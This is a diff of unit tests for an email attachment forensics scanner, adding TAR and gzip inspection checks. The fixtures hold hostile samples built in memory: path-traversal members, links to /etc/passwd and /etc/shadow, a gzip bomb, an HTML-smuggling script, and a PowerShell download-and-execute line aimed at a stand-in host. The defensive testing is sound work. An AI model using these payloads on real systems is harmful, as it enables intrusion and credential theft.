@@ -1,4 +1,5 @@
 """Phase 8.4 attachment forensics tests. Written, NOT executed by the author; verification is independent."""
+import gzip
 import hashlib
 import io
 import tarfile
@@ -42,6 +43,39 @@ def make_tar(members):
             ti = tarfile.TarInfo(name)
             ti.size = len(data)
             tf.addfile(ti, io.BytesIO(data))
+    return buf.getvalue()
+
+
+def make_tar_ex(entries):
+    """entries: (name, kind, data|linkname, mode) with kind file|sym|hard|fifo|dir."""
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w") as tf:
+        for name, kind, payload, mode in entries:
+            ti = tarfile.TarInfo(name)
+            ti.mode = mode
+            if kind == "file":
+                ti.size = len(payload)
+                tf.addfile(ti, io.BytesIO(payload))
+                continue
+            ti.type = {"sym": tarfile.SYMTYPE, "hard": tarfile.LNKTYPE, "fifo": tarfile.FIFOTYPE, "dir": tarfile.DIRTYPE}[kind]
+            if kind in ("sym", "hard"):
+                ti.linkname = payload
+            tf.addfile(ti)
+    return buf.getvalue()
+
+
+def make_sparse_tar(extra_files=()):
+    """GNU-format TAR holding one sparse-type member (header only) plus ordinary members."""
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w", format=tarfile.GNU_FORMAT) as tf:
+        for name, data in extra_files:
+            ti = tarfile.TarInfo(name)
+            ti.size = len(data)
+            tf.addfile(ti, io.BytesIO(data))
+        sp = tarfile.TarInfo("sparse.bin")
+        sp.type = tarfile.GNUTYPE_SPARSE
+        sp.size = 0
+        tf.addfile(sp)
     return buf.getvalue()
 
 
@@ -249,17 +283,16 @@ class ArchiveTests(unittest.TestCase):
             res = run(("a.zip", data))
         self.assertEqual(res["status"], "partial")
 
-    def test_tar_identified_and_partial(self):
+    def test_tar_identified_and_now_inspected(self):
+        """Phase 8.5: TAR is still identified by structure (not extension) but its contents are now inspected in memory."""
         for name in ("data.tar", "data.bin"):
             res = run((name, make_tar([("notes.txt", b"ordinary text file\n" * 5)])))
             a = res["attachments"][0]
             self.assertEqual(a["detected_type"], "tar")
             self.assertIn("ustar", a["signature_basis"])
-            self.assertEqual(res["status"], "partial")
-            self.assertTrue(res["incomplete"])
-            f = find(res, "unsupported_archive_format")[0]
-            self.assertEqual(f["classification"], "unsupported_inspection")
-            self.assertIn("NOT inspected", f["explanation"])
+            self.assertEqual(a["archive"]["entries"], 1)
+            self.assertEqual(res["status"], "ok")
+            self.assertFalse(find(res, "unsupported_archive_format"))
 
     def test_plain_text_is_not_tar(self):
         self.assertEqual(AF.identify(b"ustar is a word\n" * 100, "a.txt")["type"], "text")
@@ -287,6 +320,202 @@ class ArchiveTests(unittest.TestCase):
             res = run(("a.bin", data))
             self.assertEqual(res["status"], "partial")
             self.assertEqual(find(res, "unsupported_archive_format")[0]["classification"], "unsupported_inspection")
+
+
+class Phase85ArchiveContentTests(unittest.TestCase):
+    def test_traversal_absolute_and_executable_members(self):
+        res = run(("a.tar", make_tar([("../../evil.txt", b"x"), ("/etc/cron.d/x", b"y"), ("run.exe", PE), ("photo.jpg", PE)])))
+        self.assertEqual(find(res, "path_traversal")[0]["severity"], "high")
+        self.assertIn("absolute_path", subtypes(res))
+        self.assertIn("executable_or_script_members", subtypes(res))
+        self.assertIn("member_type_or_size_mismatch", subtypes(res))
+        self.assertTrue(any(f["member_path"] == "run.exe" for f in res["findings"] if f["subtype"] == "executable_content"))
+
+    def test_links_special_and_permissions(self):
+        res = run(("l.tar", make_tar_ex([("lnk", "sym", "../../etc/passwd", 0o777), ("h", "hard", "/etc/shadow", 0o644), ("pipe", "fifo", None, 0o644),
+                                         ("suid", "file", b"x" * 10, 0o4755), ("ok", "sym", "sibling.txt", 0o777)])))
+        self.assertIn("link_entries", subtypes(res))
+        esc = find(res, "link_target_escape")[0]
+        self.assertEqual(esc["severity"], "high")
+        self.assertEqual(esc["observed"]["count"], 2)
+        self.assertIn("special_file_member", subtypes(res))
+        self.assertIn("setuid_setgid_member", subtypes(res))
+
+    def test_symlink_path_write_and_duplicates(self):
+        res = run(("d.tar", make_tar_ex([("link", "sym", "/tmp", 0o777), ("link/payload.txt", "file", b"x", 0o644), ("dup.txt", "file", b"one", 0o644), ("DUP.txt", "file", b"twotwo", 0o644)])))
+        self.assertEqual(find(res, "symlink_path_write")[0]["severity"], "high")
+        d = find(res, "duplicate_member_paths")[0]
+        self.assertEqual(d["severity"], "high")
+        self.assertEqual(d["observed"]["conflicting"], 1)
+
+    def test_links_are_never_followed_or_extracted(self):
+        data = make_tar_ex([("lnk", "sym", "/etc/passwd", 0o777), ("a.txt", "file", b"hello world\n" * 5, 0o644)])
+        with mock.patch.object(tarfile.TarFile, "extract", side_effect=AssertionError("extract")), mock.patch.object(tarfile.TarFile, "extractfile", side_effect=AssertionError("extractfile")), \
+                mock.patch.object(tarfile.TarFile, "extractall", side_effect=AssertionError("extractall")):
+            res = AF.analyze(parsed=parsed(("a.tar", data)))
+        self.assertIn("link_entries", subtypes(res))
+
+    def test_nested_zip_member_inspected_with_member_path(self):
+        res = run(("n.tar", make_tar([("inner.zip", make_zip([("../x.txt", b"x")]))])))
+        self.assertTrue(any(f["subtype"] == "path_traversal" and f["member_path"] == "inner.zip" for f in res["findings"]))
+        self.assertEqual(res["attachments"][0]["archive"]["nested_archives"], 1)
+
+    def test_nested_tar_depth_limit(self):
+        deep = make_tar([("leaf.txt", b"x" * 40)])
+        for i in range(AF.MAX_DEPTH + 1):
+            deep = make_tar([("n%d.tar" % i, deep)])
+        res = run(("deep.tar", deep))
+        self.assertEqual(res["status"], "partial")
+        self.assertTrue(any(x.startswith("archive_depth_limit") for x in res["limits_hit"]))
+
+    def test_html_member_uses_smuggling_engine(self):
+        html = b"<script>var d=atob('aGk=');var b=new Blob([d]);var u=URL.createObjectURL(b);var a=document.createElement('a');a.download='x';a.click();</script>"
+        res = run(("h.tar", make_tar([("page.html", html)])))
+        f = find(res, "html_smuggling_in_member")[0]
+        self.assertEqual(f["classification"], "suspicious_indicator")
+        self.assertEqual(f["member_path"], "page.html")
+
+    def test_pdf_and_script_members(self):
+        pdf = b"%PDF-1.4\n1 0 obj << /OpenAction << /S /JavaScript /JS (x) >> >> endobj"
+        res = run(("p.tar", make_tar([("a.pdf", pdf), ("r.ps1", b"powershell -enc AAAA; IEX (New-Object Net.WebClient).DownloadString('http://x.example.test/a')")])))
+        self.assertIn("pdf_active_content", subtypes(res))
+        self.assertIn("script_content", subtypes(res))
+
+    def test_member_count_limit(self):
+        with mock.patch.object(AF, "MAX_ARCHIVE_MEMBERS", 3):
+            res = run(("m.tar", make_tar([("f%d.txt" % i, b"hello world\n" * 5) for i in range(10)])))
+        self.assertEqual(res["status"], "partial")
+        self.assertIn("excessive_entries", subtypes(res))
+        self.assertTrue(any(x.startswith("archive_member_limit") for x in res["limits_hit"]))
+
+    def test_member_byte_read_and_total_limits(self):
+        data = make_tar([("big.bin", b"A" * 1000), ("b.txt", b"hello world\n" * 5)])
+        with mock.patch.object(AF, "MAX_MEMBER_BYTES", 100):
+            res = run(("m.tar", data))
+        self.assertEqual(res["status"], "partial")
+        self.assertTrue(any(x.startswith("member_over_read_limit") for x in res["limits_hit"]))
+        with mock.patch.object(AF, "MAX_MEMBER_READS", 1):
+            res = run(("m.tar", data))
+        self.assertTrue(any(x.startswith("member_read_limit") for x in res["limits_hit"]))
+        with mock.patch.object(AF, "MAX_ARCHIVE_DECOMPRESSED", 500):
+            res = run(("m.tar", data))
+        self.assertTrue(any(x.startswith("archive_decompressed_bytes_limit") for x in res["limits_hit"]))
+        self.assertEqual(res["status"], "partial")
+
+    def test_long_name_and_time_limit(self):
+        res = run(("n.tar", make_tar([("a" * 300 + ".txt", b"hello world\n" * 5)])))
+        self.assertIn("very_long_name", subtypes(res))
+        with mock.patch.object(AF, "MAX_SECONDS", -1):
+            res = run(("t.tar", make_tar([("a.txt", b"hello world\n" * 5)])))
+        self.assertEqual(res["status"], "partial")
+        self.assertTrue(any(x.startswith("attachment_time_limit") for x in res["limits_hit"]))
+
+    def test_truncated_tar_is_not_clean(self):
+        full = make_tar([("a.bin", bytes(range(256)) * 4)])
+        res = run(("t.tar", full[:700]))
+        self.assertNotEqual(res["status"], "ok")
+        self.assertTrue(subtypes(res) & {"declared_size_inconsistent", "malformed_archive"})
+
+    def test_clean_tar_is_ok(self):
+        res = run(("c.tar", make_tar([("a.txt", b"hello world\n" * 5), ("b.txt", b"more text here\n" * 5)])))
+        self.assertEqual((res["status"], res["findings"]), ("ok", []))
+
+    def test_zero_length_file_is_not_sparse_and_stays_ok(self):
+        res = run(("z.tar", make_tar([("empty.txt", b""), ("a.txt", b"hello world\n" * 5)])))
+        self.assertEqual((res["status"], res["findings"]), ("ok", []))
+        self.assertEqual(res["attachments"][0]["archive"]["status"], "inspected")
+
+    def test_sparse_member_is_explicit_gap_and_partial(self):
+        data = make_sparse_tar([("a.txt", b"hello world\n" * 5), ("empty.txt", b"")])
+        with tarfile.open(fileobj=io.BytesIO(data), mode="r:") as tf:              # fixture sanity: the member really is sparse
+            self.assertEqual([m.issparse() for m in tf.getmembers()], [False, False, True])
+        res = run(("s.tar", data))
+        self.assertEqual(res["attachments"][0]["detected_type"], "tar")
+        self.assertEqual(res["attachments"][0]["archive"]["status"], "partial")
+        self.assertEqual(res["status"], "partial")
+        self.assertTrue(res["incomplete"])
+        self.assertTrue(any(x.startswith("sparse_member_not_inspected") for x in res["limits_hit"]))
+        f = find(res, "sparse_member_not_inspected")[0]
+        self.assertEqual(f["classification"], "unsupported_inspection")
+        self.assertEqual(f["member_path"], "sparse.bin")
+        self.assertIn("not inspected", f["explanation"])
+        self.assertIsNone(f["confidence_score"])
+
+    def test_sparse_member_reaches_evidence_as_uncertain(self):
+        import investigation_agent as ia
+        res = run(("s.tar", make_sparse_tar()))
+        reg, fnd = ia.build_scan_evidence({"scan_id": ia.scan_id_for(b"x"), "attachment_forensics": res})
+        self.assertTrue([f for f in fnd if f["kind"] == "uncertain"])
+
+    def test_gzip_plain_text_ok(self):
+        res = run(("a.txt.gz", gzip.compress(b"plain text content\n" * 20)))
+        a = res["attachments"][0]
+        self.assertEqual((a["detected_type"], res["status"]), ("gzip", "ok"))
+        self.assertEqual(res["findings"], [])
+
+    def test_gzip_inner_executable_and_tgz_members(self):
+        res = run(("p.gz", gzip.compress(PE)))
+        self.assertTrue(any(f["subtype"] == "executable_content" and f["member_path"] == "p" for f in res["findings"]))
+        tgz = gzip.compress(make_tar([("../x.txt", b"x"), ("s.vbs", b"WScript.Echo 1")]))
+        res = run(("a.tgz", tgz))
+        self.assertIn("path_traversal", subtypes(res))
+        self.assertEqual(res["attachments"][0]["archive"]["inner_type"], "tar")
+
+    def test_gzip_bomb_ratio_and_limit(self):
+        bomb = gzip.compress(b"\0" * (3 * 1024 * 1024))
+        self.assertIn("suspicious_compression_ratio", subtypes(run(("b.gz", bomb))))
+        with mock.patch.object(AF, "MAX_ARCHIVE_DECOMPRESSED", 1024 * 1024):
+            res = run(("b.gz", bomb))
+        self.assertEqual(res["status"], "partial")
+        self.assertIn("decompression_limit_reached", subtypes(res))
+        self.assertTrue(any(x.startswith("archive_decompressed_bytes_limit") for x in res["limits_hit"]))
+
+    def test_gzip_trailing_truncated_corrupt_and_isize(self):
+        good = gzip.compress(b"plain text content\n" * 20)
+        res = run(("t.gz", good + b"junk-appended"))
+        self.assertIn("gzip_trailing_data", subtypes(res))
+        self.assertEqual(res["status"], "partial")
+        self.assertEqual(run(("t.gz", good[:len(good) // 2]))["status"], "partial")
+        self.assertIn("truncated_gzip", subtypes(run(("t.gz", good[:len(good) // 2]))))
+        self.assertEqual(run(("c.gz", good[:10] + b"\xff" * 30))["status"], "partial")
+        bad = good[:-4] + (12345).to_bytes(4, "little")
+        self.assertIn("declared_size_inconsistent", subtypes(run(("i.gz", bad))))
+
+    def test_gzip_depth_and_budget(self):
+        data = b"x" * 100
+        for _ in range(AF.MAX_DEPTH + 2):
+            data = gzip.compress(data)
+        res = run(("g.gz", data))
+        self.assertEqual(res["status"], "partial")
+        with mock.patch.object(AF, "MAX_TOTAL_DECOMPRESS", 50):
+            res = run(("g.gz", gzip.compress(b"plain text content\n" * 20)))
+        self.assertEqual(res["status"], "partial")
+
+    def test_gzip_original_name_traversal(self):
+        import zlib
+        body = b"echo hi\n"
+        co = zlib.compressobj(9, zlib.DEFLATED, -15)
+        deflated = co.compress(body) + co.flush()
+        # hand-built header: GzipFile would strip directories, so FNAME is written explicitly (flag bit 3)
+        blob = b"\x1f\x8b\x08\x08" + (0).to_bytes(4, "little") + b"\x00\xff" + b"../../evil.sh\x00" + deflated + zlib.crc32(body).to_bytes(4, "little") + len(body).to_bytes(4, "little")
+        self.assertEqual(AF._gzip_name(blob), "../../evil.sh")
+        res = run(("x.gz", blob))
+        self.assertIn("gzip_original_name_suspicious", subtypes(res))
+
+    def test_rar_7z_cab_iso_remain_unsupported(self):
+        for data in (b"Rar!\x1a\x07\x00" + b"\0" * 20, b"7z\xbc\xaf\x27\x1c" + b"\0" * 20, b"MSCF" + b"\0" * 30):
+            res = run(("a.bin", data))
+            self.assertEqual(res["status"], "partial")
+            self.assertEqual(find(res, "unsupported_archive_format")[0]["classification"], "unsupported_inspection")
+
+    def test_evidence_and_report_for_archive_findings(self):
+        import investigation_agent as ia
+        res = run(("a.tar", make_tar([("../x.exe", PE)])))
+        reg, fnd = ia.build_scan_evidence({"scan_id": ia.scan_id_for(b"x"), "attachment_forensics": res})
+        self.assertTrue([e for e in reg if e["type"] == "AF"])
+        md = "\n".join(report.attachment_forensics_md({"attachment_forensics": res}))
+        self.assertIn("path_traversal", md)
+        self.assertEqual(ia.validate_scan_register({"scan_id": ia.scan_id_for(b"x"), "evidence_register": reg, "scan_findings": fnd}), [])
 
 
 class DocumentTests(unittest.TestCase):
